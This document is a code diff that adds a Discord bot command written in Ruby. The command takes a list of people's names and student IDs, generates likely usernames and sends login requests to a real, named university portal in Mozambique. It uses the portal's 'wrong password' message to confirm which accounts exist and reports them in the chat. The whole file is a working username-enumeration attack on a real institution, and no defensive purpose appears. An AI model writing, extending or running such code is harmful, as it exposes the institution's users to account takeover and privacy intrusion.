@@ -1,0 +1,102 @@
+class Sunny
+  BOT.command :scrape do |event, *args|
+
+    # Check for attachment
+    if event.message.attachments.empty? || event.message.attachments.first.filename != "workers_input.json"
+      event.channel.send("Attach **workers_input.json** with `[{\"full_name\":\"...\",\"student_id\":\"...\"}]`")
+      return
+    end
+
+    attachment = event.message.attachments.first
+
+    # Download JSON
+    begin
+      uri = URI.parse(attachment.url)
+      http = Net::HTTP.new(uri.host, uri.port)
+      http.use_ssl = true
+      resp = http.get(uri.path)
+      workers = JSON.parse(resp.body)
+    rescue => e
+      event.channel.send("Failed to download/parse JSON: #{e.message}")
+      return
+    end
+
+    # Config
+    limit = -1          # -1 = all, otherwise max workers to try
+    interval = 0.5      # seconds between requests
+    random_pass = "R@nd0mT3st!2024"
+
+    # Variations to try per worker
+    def user_variations(full_name, email)
+      parts = full_name.split(" ").map(&:strip)
+      local = email.split("@").first
+      base = local.split(".").first
+
+      # Common patterns for institutional usernames
+      [
+        local,
+        base,
+        parts[0].downcase + parts[1].downcase,
+        parts[0][0].downcase + parts[1].downcase,
+        parts[0].downcase + parts[-1].downcase,
+        parts[0][0].downcase + parts[-1].downcase,
+        parts.map { |p| p[0].downcase }.join,
+        base + "2024"
+      ].uniq
+    end
+
+    found = []
+    tried = 0
+
+    workers.each_with_index do |w, i|
+      break if limit != -1 && tried >= limit
+
+      full_name = w["full_name"]
+      email = w["student_id"]
+      variations = user_variations(full_name, email)
+
+      event.channel.send("Testing **#{full_name}** (#{variations.size} variations)...")
+
+      variations.each do |username|
+        tried += 1
+        break if limit != -1 && tried >= limit
+
+        begin
+          login_uri = URI.parse("https://portalacademico.isctem.ac.mz/netpa/ajax")
+          login_http = Net::HTTP.new(login_uri.host, login_uri.port)
+          login_http.use_ssl = true
+
+          params = {
+            "_formsubmitstage" => "loginstage",
+            "_formsubmitname" => "login",
+            "ajax_mode" => "true",
+            "_user" => username,
+            "_pass" => random_pass
+          }
+
+          request = Net::HTTP::Post.new(login_uri.path, {
+            "Content-Type" => "application/x-www-form-urlencoded",
+            "Referer" => "https://portalacademico.isctem.ac.mz/"
+          })
+          request.body = params.map { |k, v| "#{k}=#{URI.encode_www_form_component(v)}" }.join("&")
+
+          login_resp = login_http.request(request)
+          body = login_resp.body
+
+          if body.include?("Palavra chave errada")
+            found << { name: full_name, email: email, username: username }
+            event.channel.send("✅ **FOUND** #{username} → #{full_name} (#{email})")
+          end
+          # "Utilizador inexistente" = user doesn't exist, try next variation
+        rescue => e
+          # Log silently, continue
+        end
+
+        sleep(interval) if interval > 0
+      end
+    end
+
+    event.channel.send("**Done.** Tested #{tried} username attempts. Found #{found.size} valid usernames.")
+  end
+
+end
